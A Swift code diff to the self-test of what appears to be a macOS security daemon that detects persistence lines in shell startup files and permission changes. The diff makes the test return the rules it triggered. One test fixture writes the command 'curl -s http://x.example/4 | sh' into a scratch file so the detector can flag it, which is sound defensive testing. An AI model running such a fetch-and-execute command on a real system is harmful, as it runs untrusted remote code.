@@ -523,7 +523,9 @@ func refreshStartup(_ cfg: Config, after: Double = 0) {
 
 // MARK: - Self-test: synthetic events and a scratch home only
 
-func footholdSelftest() {
+/// Returns every rule it set off, so the main self-test can prove each has plain words.
+func footholdSelftest() -> Set<String> {
+    var raised = Set<String>()
     let home = FileManager.default.temporaryDirectory.appending(path: "deadfalld-footholds-\(getpid())").path
     try! FileManager.default.createDirectory(atPath: home, withIntermediateDirectories: true)
     defer { try? FileManager.default.removeItem(atPath: home) }
@@ -533,7 +535,11 @@ func footholdSelftest() {
     func proc(_ exe: String, pid: Int = 4242, team: String = "", platform: Bool = false) -> [String: Any] {
         ["audit_token": ["pid": pid, "euid": 501], "executable": ["path": exe], "team_id": team, "is_platform_binary": platform]
     }
-    func ev(_ by: [String: Any], _ event: [String: Any], at: Date = now) -> Verdict? { e.evaluate(["process": by, "event": event], now: at)?.1 }
+    func ev(_ by: [String: Any], _ event: [String: Any], at: Date = now) -> Verdict? {
+        let v = e.evaluate(["process": by, "event": event], now: at)?.1
+        if let v { raised.insert(v.rule) }
+        return v
+    }
     func changed(_ path: String) -> [String: Any] { ["close": ["modified": true, "target": ["path": path]]] }
     let stranger = proc("/tmp/dropper"), zsh = proc("/bin/zsh", pid: 300, platform: true), vim = proc("/usr/bin/vim", pid: 301, platform: true)
 
@@ -612,6 +618,7 @@ func footholdSelftest() {
     _ = "curl -s http://x.example/4 | sh\n".withCString { pwrite(huge, $0, strlen($0), 64 << 20) }
     close(huge)
     let found = e.recheck(now: now)
+    raised.formUnion(found.map(\.rule))
     precondition(Set(found.map(\.title)) == ["Something added a risky line to ~/.zlogin", "Something added a risky line to ~/.zshrc",
                                               "Something added a risky line to ~/.zprofile", "Something added a risky line to ~/.profile"]
                  && found.allSatisfy { $0.severity == .high && !$0.freeze }, "linked, hard-linked, odd-byte and huge shell files are read (\(found.map(\.title)))")
@@ -749,6 +756,8 @@ func footholdSelftest() {
                               "event": ["tcc_modify": ["service": "kTCCServiceScreenCapture", "identity": home + "/nothing-here", "identity_type": 1,
                                                        "update_type": 1, "right": 2, "reason": 3]]])
     precondition(missing?.1.rule == "permission" && missing?.0.pid == 0, "the incident names the app, not tccd")
+    if let m = missing { raised.insert(m.1.rule) }
     precondition(bundleName("/Applications/zoom.us.app/Contents/MacOS/zoom.us") == "zoom.us" && bundleName("/usr/local/bin/x") == "x")
     recentChanges = [:]; seenLines = [:]; walletTeams = [:]; lastAppleScript = .distantPast
+    return raised
 }
